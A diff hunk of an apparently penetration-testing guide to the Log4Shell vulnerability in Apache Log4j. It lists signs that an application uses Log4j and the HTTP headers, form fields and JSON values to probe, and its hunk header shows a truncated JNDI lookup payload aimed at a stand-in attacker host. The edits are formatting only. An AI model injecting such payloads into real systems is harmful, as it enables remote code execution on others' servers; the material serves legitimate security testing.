@@ -7,18 +7,20 @@ Critical RCE in Apache Log4j 2.x (< 2.15.0). Log4j evaluates `${jndi:ldap://atta
 ## Identifying Log4j Usage
 
 **Direct indicators:**
+
 - Stack traces with `org.apache.logging.log4j`, `log4j2.xml`, `Log4jLogger`
 - Maven/Gradle deps: `log4j-core`, `log4j-api`
 - Response headers revealing Java app servers (Tomcat, JBoss, WebLogic, WildFly)
 
 **Indirect indicators:**
+
 - Any Java app (`.jar`, `.war`, `.ear`) — Log4j is ubiquitous
 - Spring Boot, Apache Struts, Solr, VMware products, Elasticsearch (pre-8.x)
 
 ## Input Surfaces to Test
 
 | Input Surface | Injection Point | Often Overlooked |
-|--------------|----------------|-----------------|
+| -------------- | ---------------- | ----------------- |
 | HTTP Headers | `User-Agent`, `Referer`, `X-Forwarded-For`, `Accept-Language` | No |
 | Form parameters | Login username, search, comment | No |
 | JSON values | Any string field in JSON body | Yes |
